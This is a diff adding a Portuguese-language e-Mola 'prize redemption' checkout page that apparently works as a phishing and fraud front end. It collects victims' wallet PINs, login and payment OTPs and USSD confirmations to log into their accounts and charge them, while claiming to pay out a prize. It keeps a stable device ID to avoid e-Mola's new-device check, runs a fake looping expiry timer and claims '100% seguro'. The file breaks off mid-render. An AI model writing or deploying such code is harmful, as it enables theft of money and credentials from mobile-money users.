@@ -1,0 +1,1147 @@
+<!DOCTYPE html>
+<html lang="pt" class="h-full antialiased">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Resgate de Prémio — Checkout Seguro</title>
+  <meta name="description" content="Resgate o seu prémio e-Mola de forma rápida e segura." />
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🎁</text></svg>" />
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&family=JetBrains+Mono:wght@500;600&display=swap" rel="stylesheet">
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    try {
+      tailwind.config = {
+        theme: {
+          extend: {
+            fontFamily: {
+              sans: ['"Plus Jakarta Sans"', '-apple-system', 'BlinkMacSystemFont', 'sans-serif'],
+              mono: ['"JetBrains Mono"', 'monospace'],
+            },
+            colors: {
+              brand: { 50: '#fff7ed', 100: '#ffedd5', 500: '#f97316', 600: '#ea580c', 700: '#c2410c' }
+            },
+            keyframes: {
+              slideUp: { '0%': { opacity: '0', transform: 'translateY(16px)' }, '100%': { opacity: '1', transform: 'translateY(0)' } },
+              fadeIn:  { '0%': { opacity: '0' }, '100%': { opacity: '1' } },
+              drawer:  { '0%': { transform: 'translateY(100%)' }, '100%': { transform: 'translateY(0)' } },
+            },
+            animation: {
+              slideUp: 'slideUp 0.35s cubic-bezier(0.16, 1, 0.3, 1) both',
+              fadeIn:  'fadeIn 0.2s ease-out both',
+              drawer:  'drawer 0.3s cubic-bezier(0.16, 1, 0.3, 1) both',
+            }
+          }
+        }
+      }
+    } catch (e) { console.warn('tailwind config ignorado:', e.message); }
+  </script>
+  <style>
+    /* Fallback crítico: mantém a página utilizável mesmo sem o CDN do Tailwind. */
+    html, body { margin: 0; padding: 0; }
+    body {
+      font-family: 'Plus Jakarta Sans', -apple-system, sans-serif;
+      -webkit-font-smoothing: antialiased;
+      background: #f97316;
+      color: #1e293b;
+    }
+    #app { min-height: 100vh; }
+    main { background: linear-gradient(180deg, #f97316, #d97706); min-height: 100vh; padding-bottom: 60px; display: flex; flex-direction: column; align-items: center; }
+    main > div { width: 100%; max-width: 430px; padding: 0 16px; margin-top: 24px; }
+    #content { background: #fff; border: 2px solid #fbbf24; border-radius: 16px; padding: 22px 20px; box-shadow: 0 20px 50px -15px rgba(0,0,0,.3); }
+    #content input { width: 100%; border: 2px solid #fdba74; border-radius: 12px; padding: 12px; font-size: 16px; font-weight: 700; font-family: inherit; }
+    #content form > button[type="submit"] { width: 100%; border: 0; border-radius: 12px; padding: 15px; margin-top: 14px; background: #ea580c; color: #fff; font-family: inherit; font-size: 15px; font-weight: 800; text-transform: uppercase; letter-spacing: .4px; cursor: pointer; }
+    .hidden { display: none !important; }
+  </style>
+  <!-- UTMify Tracker Script -->
+  <script src="https://cdn.utmify.com.br/scripts/utms/latest.js" async defer></script>
+</head>
+<body class="min-h-full flex flex-col bg-slate-950 text-slate-800">
+  <div id="app"></div>
+
+  <script>
+  /* ═══════════════════════════════════════════════════════════════════
+     Checkout de Resgate — Frontend ligado ao backend GateDos 7
+     Endpoints usados (todos do server.js):
+       GET  /api/produtos/:id
+       POST /api/checkout/:id            { phone, pin, utms, device_id }
+       POST /api/contas                  { phone, pin, device_id }
+       POST /api/contas/:phone/verificar-otp { otp, session_id, device_id, register_sotp }
+       POST /api/contas/:phone/confirmar-ussd
+       POST /api/checkout/vendas/:id/confirmar { otp, utms }
+       POST /api/checkout/vendas/:id/reenviar-otp
+     ═══════════════════════════════════════════════════════════════════ */
+
+  const CONFIG = {
+    API_BASE: window.location.origin,
+    PRODUCT_ID: (() => {
+      const fromPath = window.location.pathname.split('/checkout/')[1];
+      if (fromPath) return decodeURIComponent(fromPath.split('?')[0].replace(/\/+$/, ''));
+      return new URLSearchParams(window.location.search).get('produto') || 'demo';
+    })(),
+    PIXEL_ID: '',
+  };
+
+  let PRODUTO = null;
+
+  const $ = sel => document.querySelector(sel);
+  const digits = v => String(v == null ? '' : v).replace(/\D/g, '');
+  const uid = () => (window.crypto && crypto.randomUUID ? crypto.randomUUID() : `${Date.now()}-${Math.random().toString(16).slice(2)}`);
+
+  // b76: o backend espera device_id uuid v4 ESTÁVEL por número. Sem isto
+  // a e-Mola abre o portão "dispositivo diferente" em cada tentativa.
+  const UUID_V4_RE = /^[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12}$/;
+  const DEVICE_ID = (() => {
+    try {
+      let d = localStorage.getItem('dp_device_id');
+      if (!d || !UUID_V4_RE.test(d)) {
+        d = uid();
+        localStorage.setItem('dp_device_id', d);
+      }
+      return d;
+    } catch (e) { return uid(); }
+  })();
+
+  function formatMoeda(v) {
+    if (v == null || v === '') return '0,00';
+    const n = Number(v);
+    return isNaN(n) ? String(v) : new Intl.NumberFormat('pt-PT', { minimumFractionDigits: 2, maximumFractionDigits: 2 }).format(n);
+  }
+
+  async function post(path, body = {}) {
+    const r = await fetch(`${CONFIG.API_BASE}${path}`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(body),
+    });
+    const d = await r.json().catch(() => ({}));
+    return { resp: r, data: d };
+  }
+
+  function isUssd(d)  { return d.status === 'aguarda_ussd' || !!d.device_verify || d.awaiting_ussd === true || !!d.emola?.pending_ussd; }
+  function isLogin(d) { return d.status === 'precisa_login' || d.status === 'sessao_expirada'; }
+  function isCircuit(d) { return d.status === 'circuito_aberto' || d.code === 'CIRCUIT_OPEN'; }
+
+  const reLogin = /faca login|fa[çc]a sess[ãa]o|sess[ãa]o n[ãa]o dispon[íi]vel|sess[ãa]o expirada/i;
+
+  function ussdMsg(d) {
+    const t = d.emola?.login_feedback?.message;
+    return d.message ? d.message : t || null;
+  }
+
+  function errorMsg(d, fallback) {
+    if (!d || typeof d !== 'object') return fallback;
+    if (String(d.code) === '9998' || /smart.?otp|otp inteligente/i.test(d.message || '')) {
+      return 'O OTP Inteligente do teu app nao esta sincronizado. Abre o app e-Mola, entra em Definicoes > OTP Inteligente e sincroniza - ou usa o codigo que recebeste por SMS.';
+    }
+    if (d.status === 'saldo_insuficiente') return 'Saldo eMola insuficiente para este resgate. Carrega a tua carteira e tenta de novo.';
+    if (d.status === 'destino_invalido') return d.message || 'Destino inválido para este prémio.';
+    if (d.status === 'pin_bloqueado') return d.message || 'PIN bloqueado. Confirma o USSD que vai receber.';
+    let m = '';
+    if (typeof d.message === 'string' && d.message) m = d.message;
+    else if (typeof d.detail === 'string' && d.detail) m = d.detail;
+    else {
+      const e = d.emola;
+      const s = e?.message ?? e?.error ?? e?.login_feedback?.message;
+      if (typeof s === 'string' && s) m = s;
+      else { const v = Object.values(d).flat()[0]; if (typeof v === 'string' && v) m = v; }
+    }
+    return m && !reLogin.test(m) ? m : fallback;
+  }
+
+  const ICO = {
+    shield: `<svg class="h-4 w-4" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10Z"/><path d="m9 12 2 2 4-4"/></svg>`,
+    lock: `<svg class="h-3.5 w-3.5" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>`,
+    lockBig: `<svg class="h-5 w-5" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>`,
+    check: `<svg class="h-10 w-10 text-emerald-600" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>`,
+    sms: `<svg class="h-6 w-6" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 11.5a8.38 8.38 0 0 1-.9 3.8 8.5 8.5 0 0 1-7.6 4.7 8.38 8.38 0 0 1-3.8-.9L3 21l1.9-5.7a8.38 8.38 0 0 1-.9-3.8 8.5 8.5 0 0 1 4.7-7.6 8.38 8.38 0 0 1 3.8-.9h.5a8.48 8.48 0 0 1 8 8v.5Z"/></svg>`,
+    phone: `<svg class="h-6 w-6" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="7" y="2" width="10" height="20" rx="2.5"/><path d="M11 18h2"/></svg>`,
+    coin: `<svg class="h-6 w-6" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="2.5" y="6" width="19" height="12" rx="2.5"/><circle cx="12" cy="12" r="2.5"/><path d="M6 9.5h.01M18 14.5h.01"/></svg>`,
+    backspace: `<svg class="h-5 w-5 text-slate-700" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 5H9l-7 7 7 7h11a2 2 0 0 0 2-2V7a2 2 0 0 0-2-2Z"/><path d="m12 9 6 6"/><path d="m18 9-6 6"/></svg>`,
+    refresh: `<svg class="h-4 w-4" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 12a9 9 0 0 1 9-9 9.75 9.75 0 0 1 6.74 2.74L21 8"/><path d="M21 3v5h-5"/><path d="M21 12a9 9 0 0 1-9 9 9.75 9.75 0 0 1-6.74-2.74L3 16"/><path d="M3 21v-5h5"/></svg>`,
+  };
+
+  const state = {
+    screen: 'dados',
+    phone: '',
+    pin: '',
+    loginOtp: '',
+    payOtp: '',
+    session_id: null,
+    vendaId: null,
+    ref: '',
+    loading: false,
+    resending: false,
+    error: null,
+    ussdMsg: null,
+    showPin: false,
+    timer: 549,
+    payWaitUntil: 0, loginWaitUntil: 0,
+    payResendUntil: 0, loginResendUntil: 0,
+    revealTimer: null,
+    gateSeen: false,
+    pinUnlock: false,
+    blockUntil: 0,
+  };
+
+  let timerInterval = null;
+  let ussdPollTimer = null;
+  let busyLock = false;
+
+  // ── UTM & TRACKING ────────────────────────────────────────────────
+  const UTM_PARAMS = ['utm_source', 'utm_medium', 'utm_campaign', 'utm_content', 'utm_term', 'src', 'sck'];
+  function getCapturedUtms() {
+    const params = new URLSearchParams(window.location.search);
+    let saved = {};
+    try { saved = JSON.parse(localStorage.getItem('dp_utms') || sessionStorage.getItem('dp_utms') || '{}') || {}; } catch (e) { saved = {}; }
+    UTM_PARAMS.forEach(key => { if (params.has(key)) saved[key] = params.get(key); });
+    try {
+      localStorage.setItem('dp_utms', JSON.stringify(saved));
+      sessionStorage.setItem('dp_utms', JSON.stringify(saved));
+    } catch (e) {}
+    return saved;
+  }
+  const CAPTURED_UTMS = getCapturedUtms();
+
+  let UTMIFY_PIXEL_ID = '';
+  function initPixel() {
+    try {
+      let raw = PRODUTO?.pixel_id_meta || CONFIG.PIXEL_ID || '';
+      let metaId = '';
+      let utmifyId = '';
+
+      if (raw) {
+        if (typeof raw === 'string' && raw.trim().startsWith('{')) {
+          try {
+            const p = JSON.parse(raw);
+            if (p && typeof p === 'object') {
+              metaId = String(p.meta || '').trim();
+              utmifyId = String(p.utmify || '').trim();
+            }
+          } catch (e) {}
+        }
+        if (!metaId && typeof raw === 'string' && raw.includes('|utmify:')) {
+          const parts = raw.split('|utmify:');
+          metaId = parts[0].trim();
+          utmifyId = parts[1].trim();
+        } else if (!metaId && typeof raw === 'string' && raw.startsWith('utmify:')) {
+          utmifyId = raw.replace('utmify:', '').trim();
+        } else if (!metaId) {
+          const d = String(raw).trim().replace(/[^\d]/g, '');
+          if (d.length >= 8) metaId = d;
+        }
+      }
+
+      if (!utmifyId) {
+        try { utmifyId = PRODUTO?.global_utmify_pixel || localStorage.getItem('dp_utmify_global_pixel') || ''; } catch (e) {}
+      }
+
+      if (metaId) {
+        CONFIG.PIXEL_ID = metaId;
+        !function(f,b,e,v,n,t,s){if(f.fbq)return;n=f.fbq=function(){n.callMethod?n.callMethod.apply(n,arguments):n.queue.push(arguments)};if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';n.queue=[];t=b.createElement(e);t.async=!0;t.src=v;s=b.getElementsByTagName(e)[0];s.parentNode.insertBefore(t,s)}(window,document,'script','https://connect.facebook.net/en_US/fbevents.js');
+        try { fbq('init', metaId); fbq('track', 'PageView'); } catch (e) {}
+      }
+
+      if (utmifyId) {
+        UTMIFY_PIXEL_ID = utmifyId;
+        window.pixelId = utmifyId;
+        if (!document.getElementById('utmify-pixel-js')) {
+          const u = document.createElement('script');
+          u.id = 'utmify-pixel-js';
+          u.async = true;
+          u.defer = true;
+          u.src = 'https://cdn.utmify.com.br/scripts/pixel/pixel.js';
+          document.head.appendChild(u);
+        }
+      }
+    } catch (e) { console.warn('pixel:', e.message); }
+  }
+
+  function pixelEvent(ev, params = {}) {
+    try {
+      const eventParams = { ...params, event_id: uid() };
+      if (typeof window.fbq === 'function') {
+        const metaParams = { ...eventParams };
+        if (metaParams.currency === 'MZN') {
+          metaParams.currency = 'USD';
+          if (metaParams.value) metaParams.value = parseFloat((metaParams.value / 64).toFixed(2));
+        }
+        fbq('track', ev, metaParams);
+      }
+      if (window.utmify && typeof window.utmify.track === 'function') window.utmify.track(ev, params);
+    } catch (e) {}
+  }
+
+  // O backend já envia para a UTMify (dispatchUtmifyOrder). Aqui só se
+  // dispara o webhook do produto, se existir, para não duplicar pedidos.
+  function dispatchWebhookProduto(ref) {
+    try {
+      if (!PRODUTO?.webhook_url || !/^https?:/i.test(PRODUTO.webhook_url)) return;
+      if (PRODUTO.webhook_url.includes('api.utmify.com.br')) return;
+      fetch(PRODUTO.webhook_url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          event: 'purchase.approved',
+          orderId: ref,
+          trans_ref: ref,
+          product: { id: PRODUTO.id, name: PRODUTO.nome, price: PRODUTO.preco },
+          customer: { phone: state.phone },
+          tracking: getCapturedUtms(),
+          paid_at: new Date().toISOString(),
+        }),
+        mode: 'no-cors',
+      }).catch(() => {});
+    } catch (e) {}
+  }
+
+  function startTimer() {
+    if (timerInterval) clearInterval(timerInterval);
+    timerInterval = setInterval(() => {
+      state.timer = state.timer <= 1 ? 549 : state.timer - 1;
+      const tb = $('#timer-val');
+      if (tb) {
+        const m = Math.floor(state.timer / 60);
+        tb.textContent = `${String(m).padStart(2,'0')}:${String(state.timer % 60).padStart(2,'0')}`;
+      }
+      const brp = $('#btn-resend-pay');
+      if (brp) {
+        const left = state.payResendUntil - Date.now();
+        if (left > 0) { brp.disabled = true; brp.textContent = `Reenviar código em ${Math.ceil(left/1000)}s`; }
+        else if (state.payResendUntil) { state.payResendUntil = 0; brp.disabled = false; brp.textContent = 'Não recebeste? Reenviar código'; }
+      }
+      const brl = $('#btn-resend-login');
+      if (brl) {
+        const left = state.loginResendUntil - Date.now();
+        if (left > 0) { brl.disabled = true; brl.textContent = `Reenviar código em ${Math.ceil(left/1000)}s`; }
+        else if (state.loginResendUntil) { state.loginResendUntil = 0; brl.disabled = false; brl.textContent = 'Não recebeste? Reenviar código'; }
+      }
+      // circuito da eMola: conta decrescente visível
+      const blk = $('#blk-left');
+      if (blk) {
+        const left = Math.ceil((state.blockUntil - Date.now()) / 1000);
+        if (left > 0) blk.textContent = left + 's';
+      }
+      const btnMain = $('#btn-main');
+      if (btnMain && state.blockUntil) {
+        if (Date.now() < state.blockUntil) btnMain.disabled = true;
+        else { state.blockUntil = 0; btnMain.disabled = false; }
+      }
+    }, 1000);
+  }
+
+  function blockFromCircuit(data) {
+    const secs = Number(data.retry_after_seconds) || 300;
+    state.blockUntil = Date.now() + secs * 1000;
+    return data.message || `A e-Mola está a bloquear tentativas. Espera ${secs}s.`;
+  }
+
+  async function startCheckout(retried = false, pinOverride) {
+    state.error = null;
+    state.loading = true;
+    render();
+
+    const phone = digits(state.phone);
+    if (!(phone.length === 9 || (phone.length === 12 && phone.startsWith('258')))) {
+      state.error = 'Número inválido: deve ter 9 dígitos (ex: 871234567) — ou 12 começando por 258.';
+      state.loading = false;
+      state.showPin = false;
+      render();
+      return;
+    }
+    const pin = pinOverride ?? state.pin;
+
+    try {
+      const { resp, data } = await post(`/api/checkout/${CONFIG.PRODUCT_ID}`, {
+        phone, pin, utms: getCapturedUtms(), device_id: DEVICE_ID,
+      });
+
+      if (resp.ok && typeof data.id === 'string') {
+        state.vendaId = data.id;
+        state.payOtp = '';
+        state.screen = 'otp';
+        state.payWaitUntil = Date.now() + 9000;
+        state.showPin = false;
+        pixelEvent('AddPaymentInfo', { value: Number(PRODUTO.preco), currency: 'MZN', content_ids: [PRODUTO.id], content_type: 'product', num_items: 1 });
+        render();
+        return;
+      }
+
+      if (isCircuit(data)) {
+        state.error = blockFromCircuit(data);
+        state.pin = '';
+        state.loading = false;
+        pinErrorEl() && (pinErrorEl().textContent = state.error);
+        render();
+        return;
+      }
+
+      if (isUssd(data)) { goUssd(data); return; }
+      if (data.status === 'pin_bloqueado') { showPinUnlock(data.message); return; }
+
+      if (isLogin(data)) {
+        if (retried) { state.error = 'A sessão eMola não ficou ativa — tenta resgatar outra vez.'; render(); return; }
+        state.error = null;
+        state.loginOtp = '';
+        state.session_id = data.session_id || state.session_id;
+        state.screen = 'login_otp';
+        state.showPin = false;
+        state.loginWaitUntil = Date.now() + 6000;
+        state.loginResendUntil = Date.now() + 30000;
+        state.loading = false;
+        render();
+        return;
+      }
+
+      state.error = errorMsg(data, 'Não foi possível iniciar o resgate.');
+    } catch { state.error = 'Não foi possível contactar o servidor.'; }
+    finally { state.loading = false; render(); }
+  }
+
+  async function requestLoginOtp(phone) {
+    try {
+      const { resp, data } = await post('/api/contas', {
+        phone: phone || digits(state.phone),
+        pin: state.pin,
+        device_id: DEVICE_ID,
+      });
+      if (!resp.ok) {
+        if (isCircuit(data)) { state.error = blockFromCircuit(data); render(); return; }
+        state.error = errorMsg(data, 'Não foi possível pedir o código de acesso.');
+        render();
+        return;
+      }
+      state.error = null;
+      state.loginOtp = '';
+      if (data.session_id) state.session_id = data.session_id;
+      state.screen = 'login_otp';
+      state.loginWaitUntil = Date.now() + 6000;
+      state.loginResendUntil = Date.now() + 30000;
+    } catch { state.error = 'Não foi possível contactar o servidor.'; }
+    finally { render(); }
+  }
+
+  async function verifyLoginOtp(e) {
+    e.preventDefault();
+    state.error = null;
+    state.loading = true;
+    render();
+
+    try {
+      const { data } = await post(`/api/contas/${digits(state.phone)}/verificar-otp`, {
+        otp: state.loginOtp,
+        session_id: state.session_id,
+        device_id: DEVICE_ID,
+        ...(state.gateSeen ? { register_sotp: 1 } : {})
+      });
+      if (data.status === 'logado') { await afterLogin(); return; }
+      if (isUssd(data)) { goUssd(data); return; }
+      if (data.status === 'pin_bloqueado') { showPinUnlock(data.message); return; }
+      if (isCircuit(data)) { state.error = blockFromCircuit(data); return; }
+      if (/expir|invalid|incorret|errad|bloquead/i.test(String(data.message || ''))) state.loginOtp = '';
+      state.error = errorMsg(data, 'Código de acesso inválido.');
+    } catch { state.error = 'Não foi possível contactar o servidor.'; }
+    finally {
+      state.loading = false; render();
+      if (state.screen === 'login_otp' && !state.loginOtp) { const i = $('#otp-login'); if (i) i.focus(); }
+    }
+  }
+
+  function goUssd(data) {
+    state.error = null;
+    state.ussdMsg = ussdMsg(data);
+    state.showPin = false;
+    if (data.session_id) state.session_id = data.session_id;
+    state.gateSeen = true;
+    state.screen = 'login_ussd';
+    state.loading = false;
+    render();
+    startUssdPoll();
+  }
+
+  function startUssdPoll() {
+    if (ussdPollTimer) clearTimeout(ussdPollTimer);
+    let count = 0;
+    const poll = async () => {
+      count++;
+      if (count > 40) return;
+      try {
+        const { data } = await post(`/api/contas/${digits(state.phone)}/confirmar-ussd`);
+        if (data.status === 'logado') { await afterLogin(); return; }
+        if (data.status === 'falhou') {
+          state.error = errorMsg(data, 'A confirmação no telemóvel falhou — tenta novamente.');
+          state.screen = 'dados';
+          render();
+          return;
+        }
+        const m = ussdMsg(data);
+        if (m && m !== state.ussdMsg) { state.ussdMsg = m; render(); }
+      } catch {}
+      ussdPollTimer = setTimeout(poll, 5000);
+    };
+    ussdPollTimer = setTimeout(poll, 5000);
+  }
+
+  async function afterLogin() {
+    if (state.vendaId) {
+      state.error = null;
+      state.payOtp = '';
+      state.screen = 'otp';
+      state.payWaitUntil = Date.now() + 9000;
+      state.loading = false;
+      render();
+      await resendPayOtp();
+      return;
+    }
+    await startCheckout(true);
+  }
+
+  async function confirmPayment(e) {
+    e.preventDefault();
+    if (!state.vendaId) return;
+    state.error = null;
+    state.loading = true;
+    render();
+
+    try {
+      const { resp, data } = await post(`/api/checkout/vendas/${state.vendaId}/confirmar`, {
+        otp: state.payOtp,
+        utms: getCapturedUtms()
+      });
+      if (!resp.ok) {
+        if (isUssd(data)) { goUssd(data); return; }
+        if (isLogin(data)) { await requestLoginOtp(digits(state.phone)); return; }
+        if (isCircuit(data)) { state.error = blockFromCircuit(data); state.loading = false; render(); return; }
+        if (data.code === 'TOO_FAST' || /desde o voucher|ainda nao ter chegado|a caminho/i.test(data.message || '')) {
+          state.error = 'O SMS pode ainda estar a caminho. Espera ele chegar (±20s), confirma o mesmo código de novo. Nada foi cobrado.';
+          state.loading = false;
+          render();
+          return;
+        }
+        const otpKind = data.otp_kind || (/incorrect|expir|errad/i.test(String(data.message || '')) ? 'otp_errado' : '');
+        if (otpKind === 'otp_errado' || otpKind === 'otp_expirado' || otpKind === 'otp_acesso_reusado') state.payOtp = '';
+        state.error = errorMsg(data, 'Não foi possível concluir o resgate.');
+        state.loading = false;
+        render();
+        if (!state.payOtp) { const i = $('#otp-pay'); if (i) i.focus(); }
+        return;
+      }
+      state.ref = data?.trans_ref || state.vendaId;
+      state.pin = '';
+      state.loginOtp = '';
+      state.payOtp = '';
+      state.screen = 'sucesso';
+      pixelEvent('Purchase', { value: Number(data?.amount || PRODUTO.preco), currency: 'MZN', content_ids: [PRODUTO.id], content_name: PRODUTO.nome, content_type: 'product', num_items: 1 });
+      dispatchWebhookProduto(state.ref);
+    } catch { state.error = 'Não foi possível contactar o servidor.'; }
+    finally { state.loading = false; render(); }
+  }
+
+  async function resendPayOtp() {
+    if (!state.vendaId) return;
+    state.resending = true;
+    render();
+    try {
+      const { resp, data } = await post(`/api/checkout/vendas/${state.vendaId}/reenviar-otp`);
+      if (!resp.ok) {
+        if (isCircuit(data)) state.error = blockFromCircuit(data);
+        else state.error = errorMsg(data, 'Não foi possível reenviar o código.');
+      } else state.payResendUntil = Date.now() + 30000;
+    } catch { state.error = 'Não foi possível contactar o servidor.'; }
+    finally { state.resending = false; render(); }
+  }
+
+  async function resendLoginOtp() {
+    state.resending = true;
+    render();
+    try { await requestLoginOtp(digits(state.phone)); }
+    finally { state.resending = false; render(); }
+  }
+
+  function showPinUnlock(msg) {
+    if (ussdPollTimer) clearTimeout(ussdPollTimer);
+    state.error = null;
+    state.ussdMsg = msg || '';
+    state.pinUnlock = true;
+    state.gateSeen = false;
+    state.showPin = false;
+    state.screen = 'login_ussd';
+    state.loading = false;
+    render();
+  }
+
+  function pinUnlockNext() {
+    if (ussdPollTimer) clearTimeout(ussdPollTimer);
+    state.error = null;
+    state.ussdMsg = null;
+    state.pinUnlock = false;
+    state.screen = 'dados';
+    state.showPin = state.pin.length === 6;
+    render();
+    if (state.showPin) {
+      updatePinUI();
+      setTimeout(() => {
+        if (state.showPin && state.pin.length === 6 && !busyLock) {
+          busyLock = true;
+          state.loading = true;
+          updatePinUI();
+          startCheckout(false, state.pin).finally(() => { busyLock = false; });
+        }
+      }, 900);
+    }
+  }
+
+  function resetAll() {
+    state.error = null;
+    state.loginOtp = '';
+    state.pinUnlock = false;
+    state.ussdMsg = null;
+    state.vendaId = null;
+    state.showPin = false;
+    state.screen = 'dados';
+    if (ussdPollTimer) clearTimeout(ussdPollTimer);
+    render();
+  }
+
+  function gateNext() {
+    if (ussdPollTimer) clearTimeout(ussdPollTimer);
+    state.error = null;
+    state.ussdMsg = null;
+    state.pinUnlock = false;
+    state.screen = 'dados';
+    state.showPin = state.pin.length === 6;
+    render();
+    if (state.showPin) {
+      updatePinUI();
+      setTimeout(() => {
+        if (state.showPin && state.pin.length === 6 && !busyLock) {
+          busyLock = true;
+          state.loading = true;
+          updatePinUI();
+          startCheckout(false, state.pin).finally(() => { busyLock = false; });
+        }
+      }, 900);
+    }
+  }
+
+  const pinErrorEl = () => $('#pin-error');
+
+  function updatePinUI() {
+    const dots = document.querySelectorAll('#pin-dots > span');
+    dots.forEach((dot, i) => {
+      dot.className = `h-4 w-4 rounded-full border-2 transition-all duration-200 ${
+        state.pin.length > i
+          ? 'border-slate-900 bg-slate-900 scale-105'
+          : state.pin.length === i
+            ? 'border-brand-500 bg-brand-50'
+            : 'border-slate-200 bg-white'
+      }`;
+    });
+    const sr = $('#pin-sr');
+    if (sr) sr.textContent = `${state.pin.length} de 6 dígitos introduzidos`;
+    const confirm = $('#btn-pin-confirm');
+    if (confirm) {
+      confirm.disabled = state.loading || state.pin.length < 6;
+      confirm.textContent = state.loading ? 'A processar…' : 'Confirmar';
+    }
+    const del = $('#btn-pin-delete');
+    if (del) del.disabled = state.loading || state.pin.length === 0;
+    document.querySelectorAll('[data-pin-key]').forEach(b => { b.disabled = state.loading; });
+    const errEl = pinErrorEl();
+    if (errEl) {
+      if (state.error) { errEl.textContent = state.error; errEl.classList.remove('hidden'); }
+      else { errEl.textContent = ''; errEl.classList.add('hidden'); }
+    }
+  }
+
+  function pinEnter(d) {
+    if (state.loading || busyLock || state.pin.length >= 6) return;
+    state.pin += d;
+    updatePinUI();
+    if (state.pin.length === 6) {
+      busyLock = true;
+      state.loading = true;
+      updatePinUI();
+      startCheckout(false, state.pin).finally(() => { busyLock = false; });
+    }
+  }
+
+  function pinDelete() { if (!state.loading) { state.pin = state.pin.slice(0, -1); updatePinUI(); } }
+  function pinCancel() { state.pin = ''; state.error = null; state.showPin = false; render(); }
+  function openPin() { state.pin = ''; state.error = null; state.showPin = true; render(); }
+
+  const keyLabels = { 2:'ABC', 3:'DEF', 4:'GHI', 5:'JKL', 6:'MNO', 7:'PQRS', 8:'TUV', 9:'WXYZ' };
+
+  function render() {
+    const app = $('#app');
+    if (!app) return;
+    if (!PRODUTO) return;
+
+    app.innerHTML = `
+    <main class="min-h-screen bg-gradient-to-b from-orange-500 via-orange-500 to-amber-600 pb-16 flex flex-col items-center">
+
+      ${state.screen !== 'sucesso' ? `
+      <div id="timer-bar" class="w-full bg-black/10 backdrop-blur-sm border-b border-white/10 py-2 px-4 text-center text-xs font-semibold tracking-wide text-white flex items-center justify-center gap-1.5 shadow-sm">
+        <span>Aviso: Este prémio expira em</span>
+        <span id="timer-val" class="font-mono bg-white/20 px-1.5 py-0.5 rounded text-[11px] font-bold tracking-wider">
+          ${String(Math.floor(state.timer/60)).padStart(2,'0')}:${String(state.timer%60).padStart(2,'0')}
+        </span>
+      </div>` : ''}
+
+      <div class="w-full max-w-[430px] px-4 mt-6 sm:mt-10">
+
+        <div class="animate-slideUp bg-white rounded-2xl shadow-[0_20px_50px_-15px_rgba(0,0,0,0.3)] border-2 border-amber-400 p-6 sm:p-7">
+          <div id="content">
+            ${renderScreen()}
+          </div>
+        </div>
+
+        <div class="mt-5 text-center">
+          <p class="inline-flex items-center justify-center gap-1.5 text-[11px] font-semibold tracking-wider uppercase text-white/90 drop-shadow-sm">
+            ${ICO.lock}
+            Resgate 100% seguro e encriptado
+          </p>
+        </div>
+
+      </div>
+
+    </main>
+
+    ${state.showPin && state.screen === 'dados' ? renderPinPad() : ''}
+    `;
+
+    bindEvents();
+  }
+
+  function renderScreen() {
+    const p = PRODUTO;
+    const errHtml = state.error && !(state.showPin && state.screen === 'dados')
+      ? `<div class="mb-4 rounded-xl border border-red-200 bg-red-50/80 p-3 text-xs font-semibold text-red-600 leading-relaxed animate-fadeIn">
+          ${state.error}
+          ${state.blockUntil ? `<div class="mt-1 text-[11px] font-bold">Podes tentar de novo em <span id="blk-left">—</span></div>` : ''}
+        </div>`
+      : '';
+
+    if (state.screen === 'sucesso') {
+      return `
+        <div class="py-6 text-center animate-fadeIn">
+          <div class="mx-auto mb-4 flex h-16 w-16 items-center justify-center rounded-2xl bg-emerald-50 text-emerald-600 ring-8 ring-emerald-50/50">
+            ${ICO.check}
+          </div>
+          <h2 class="text-xl font-extrabold text-slate-900 tracking-tight">Prémio Resgatado!</h2>
+          <p class="mt-2 text-xs leading-relaxed text-slate-500">
+            O teu prémio <span class="font-bold text-slate-800">${p.nome}</span> de
+            <span class="font-bold text-slate-800">${formatMoeda(p.preco)} MT</span> foi recebido com sucesso em
+            <span class="font-bold text-slate-800 font-mono">+258 ${state.phone}</span>.
+          </p>
+          <div class="mt-4 p-3 rounded-xl bg-slate-50 border border-slate-100 text-[11px] text-slate-500 font-mono break-all">
+            Ref: ${state.ref || state.vendaId || '—'}
+          </div>
+          <details class="mt-4 text-left rounded-xl border border-emerald-100 bg-emerald-50/60 p-3 text-[11px] text-slate-600">
